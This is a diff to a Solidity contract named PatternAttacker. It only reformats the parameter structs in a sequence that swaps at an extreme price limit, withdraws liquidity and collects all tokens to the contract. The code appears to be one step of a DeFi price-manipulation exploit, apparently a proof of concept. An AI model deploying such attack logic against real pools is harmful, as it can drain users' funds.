@@ -69,19 +69,12 @@ contract PatternAttacker {
         pool.swap(address(this), false, int256(swapAmount), 1461446703485210103287273052203988822378723970341, "");
         npm.decreaseLiquidity(
             INonfungiblePositionManager.DecreaseLiquidityParams({
-                tokenId: tokenId,
-                liquidity: liq,
-                amount0Min: 0,
-                amount1Min: 0,
-                deadline: block.timestamp
+                tokenId: tokenId, liquidity: liq, amount0Min: 0, amount1Min: 0, deadline: block.timestamp
             })
         );
         npm.collect(
             INonfungiblePositionManager.CollectParams({
-                tokenId: tokenId,
-                recipient: address(this),
-                amount0Max: type(uint128).max,
-                amount1Max: type(uint128).max
+                tokenId: tokenId, recipient: address(this), amount0Max: type(uint128).max, amount1Max: type(uint128).max
             })
         );
     }
